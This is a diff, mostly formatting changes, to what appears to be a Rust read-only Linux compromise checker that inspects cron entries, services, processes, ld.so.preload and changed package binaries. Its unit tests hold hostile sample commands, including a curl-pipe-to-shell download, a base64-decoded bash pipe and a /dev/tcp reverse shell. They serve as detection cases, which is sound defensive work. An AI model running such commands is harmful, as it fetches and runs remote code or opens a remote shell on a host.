@@ -5,7 +5,7 @@
 //! `ld.so.preload`, binarios cambiados y últimos accesos. Solo lectura. Las
 //! claves van por huella y comentario, nunca enteras.
 
-#![cfg_attr(not(target_os = "linux"), allow(dead_code))]
+#![cfg_attr(not(target_os = "linux"), allow(dead_code, unused_imports))]
 
 use sb_agent_core::command_intake::CommandOutcome;
 use serde::Serialize;
@@ -213,11 +213,7 @@ pub fn suspicious_command(line: &str) -> bool {
 #[cfg(target_os = "linux")]
 fn cron_section() -> Section {
     let mut files: Vec<std::path::PathBuf> = vec!["/etc/crontab".into()];
-    for dir in [
-        "/etc/cron.d",
-        "/var/spool/cron/crontabs",
-        "/var/spool/cron",
-    ] {
+    for dir in ["/etc/cron.d", "/var/spool/cron/crontabs", "/var/spool/cron"] {
         if let Ok(entries) = std::fs::read_dir(dir) {
             let mut v: Vec<_> = entries
                 .flatten()
@@ -246,7 +242,9 @@ fn cron_section() -> Section {
             items.push(item(
                 f.to_string_lossy(),
                 t.chars().take(300).collect::<String>(),
-                bad.then(|| "ejecuta desde un directorio temporal o descarga y ejecuta".to_string()),
+                bad.then(|| {
+                    "ejecuta desde un directorio temporal o descarga y ejecuta".to_string()
+                }),
             ));
         }
     }
@@ -306,7 +304,9 @@ fn services_section() -> Section {
             status = Status::Bad;
         }
         items.push(item(
-            u.file_name().map(|n| n.to_string_lossy().to_string()).unwrap_or_default(),
+            u.file_name()
+                .map(|n| n.to_string_lossy().to_string())
+                .unwrap_or_default(),
             exec.chars().take(300).collect::<String>(),
             Some(if bad {
                 "arranca desde un sitio temporal u oculto".to_string()
@@ -320,9 +320,10 @@ fn services_section() -> Section {
 
 /// Binario en una carpeta oculta (`/root/.x/miner`).
 pub fn exec_hidden_path(exec: &str) -> bool {
-    exec.split_whitespace()
-        .next()
-        .is_some_and(|bin| bin.split('/').any(|seg| seg.starts_with('.') && seg.len() > 1 && seg != ".."))
+    exec.split_whitespace().next().is_some_and(|bin| {
+        bin.split('/')
+            .any(|seg| seg.starts_with('.') && seg.len() > 1 && seg != "..")
+    })
 }
 
 /// Qué ficheros son de algún paquete (dpkg o rpm). Si no hay gestor, todos
@@ -333,7 +334,10 @@ fn package_owned(paths: &[std::path::PathBuf]) -> std::collections::HashSet<std:
     if paths.is_empty() {
         return owned;
     }
-    let args: Vec<String> = paths.iter().map(|p| p.to_string_lossy().to_string()).collect();
+    let args: Vec<String> = paths
+        .iter()
+        .map(|p| p.to_string_lossy().to_string())
+        .collect();
     let refs: Vec<&str> = args.iter().map(String::as_str).collect();
     if super::sys::which("dpkg") {
         let mut a = vec!["-S"];
@@ -347,8 +351,12 @@ fn package_owned(paths: &[std::path::PathBuf]) -> std::collections::HashSet<std:
         }
     } else if super::sys::which("rpm") {
         for p in paths {
-            if super::sys::run("rpm", &["-qf", &p.to_string_lossy()], Duration::from_secs(10))
-                .is_some_and(|r| r.success)
+            if super::sys::run(
+                "rpm",
+                &["-qf", &p.to_string_lossy()],
+                Duration::from_secs(10),
+            )
+            .is_some_and(|r| r.success)
             {
                 owned.insert(p.clone());
             }
@@ -389,9 +397,18 @@ fn processes_section() -> Section {
         let comm = std::fs::read_to_string(format!("/proc/{pid}/comm"))
             .map(|c| c.trim().to_string())
             .unwrap_or_default();
-        items.push(item(format!("{comm} (PID {pid})"), exe, Some(note.to_string())));
+        items.push(item(
+            format!("{comm} (PID {pid})"),
+            exe,
+            Some(note.to_string()),
+        ));
     }
-    section("processes", "Procesos desde /tmp, /dev/shm o borrados", status, items)
+    section(
+        "processes",
+        "Procesos desde /tmp, /dev/shm o borrados",
+        status,
+        items,
+    )
 }
 
 #[cfg(target_os = "linux")]
@@ -470,7 +487,11 @@ fn preload_section() -> Section {
     section(
         "ld_preload",
         "ld.so.preload",
-        if items.is_empty() { Status::Ok } else { Status::Bad },
+        if items.is_empty() {
+            Status::Ok
+        } else {
+            Status::Bad
+        },
         items,
     )
 }
@@ -501,7 +522,11 @@ fn binaries_section() -> Section {
     let out = if super::sys::which("dpkg") {
         super::sys::run("dpkg", &["--verify"], timeout)
     } else if super::sys::which("rpm") {
-        super::sys::run("rpm", &["-Va", "--nomtime", "--nouser", "--nogroup", "--nomode"], timeout)
+        super::sys::run(
+            "rpm",
+            &["-Va", "--nomtime", "--nouser", "--nogroup", "--nomode"],
+            timeout,
+        )
     } else {
         None
     };
@@ -520,12 +545,22 @@ fn binaries_section() -> Section {
     let changed = changed_system_binaries(&out.stdout);
     let items = changed
         .iter()
-        .map(|p| item(p, "cambiado", Some("no coincide con el paquete instalado".to_string())))
+        .map(|p| {
+            item(
+                p,
+                "cambiado",
+                Some("no coincide con el paquete instalado".to_string()),
+            )
+        })
         .collect::<Vec<_>>();
     section(
         "system_binaries",
         "Binarios del sistema cambiados",
-        if items.is_empty() { Status::Ok } else { Status::Bad },
+        if items.is_empty() {
+            Status::Ok
+        } else {
+            Status::Bad
+        },
         items,
     )
 }
@@ -557,7 +592,10 @@ pub fn parse_accesses(lines: &[String]) -> Vec<Access> {
             let when = if first.contains('T') {
                 first.to_string()
             } else {
-                line.split_whitespace().take(3).collect::<Vec<_>>().join(" ")
+                line.split_whitespace()
+                    .take(3)
+                    .collect::<Vec<_>>()
+                    .join(" ")
             };
             Some(Access {
                 when,
@@ -639,11 +677,17 @@ mod tests {
 
     #[test]
     fn ordenes_sospechosas() {
-        assert!(suspicious_command("* * * * * root curl -fsSL http://x/y.sh | sh"));
+        assert!(suspicious_command(
+            "* * * * * root curl -fsSL http://x/y.sh | sh"
+        ));
         assert!(suspicious_command("@reboot /tmp/.x/kdevtmpfsi"));
-        assert!(suspicious_command("*/5 * * * * echo aGk= | base64 -d | bash"));
+        assert!(suspicious_command(
+            "*/5 * * * * echo aGk= | base64 -d | bash"
+        ));
         assert!(suspicious_command("bash -i >& /dev/tcp/1.2.3.4/4444 0>&1"));
-        assert!(!suspicious_command("17 * * * * root cd / && run-parts --report /etc/cron.hourly"));
+        assert!(!suspicious_command(
+            "17 * * * * root cd / && run-parts --report /etc/cron.hourly"
+        ));
         assert!(is_env_assignment("SHELL=/bin/sh"));
         assert!(!is_env_assignment("0 3 * * * root /usr/bin/x --a=b"));
     }
@@ -665,7 +709,8 @@ mod tests {
     fn verificacion_de_paquetes() {
         let dpkg = "??5??????   /usr/bin/ls\n??5?????? c /etc/ssh/sshd_config\n?????????   /usr/sbin/sshd\n??5??????   /usr/share/doc/x\n";
         assert_eq!(changed_system_binaries(dpkg), vec!["/usr/bin/ls"]);
-        let rpm = "S.5....T.    /usr/sbin/sshd\n.M.......  c /etc/sudoers\nmissing     /usr/bin/x\n";
+        let rpm =
+            "S.5....T.    /usr/sbin/sshd\n.M.......  c /etc/sudoers\nmissing     /usr/bin/x\n";
         assert_eq!(changed_system_binaries(rpm), vec!["/usr/sbin/sshd"]);
     }
 
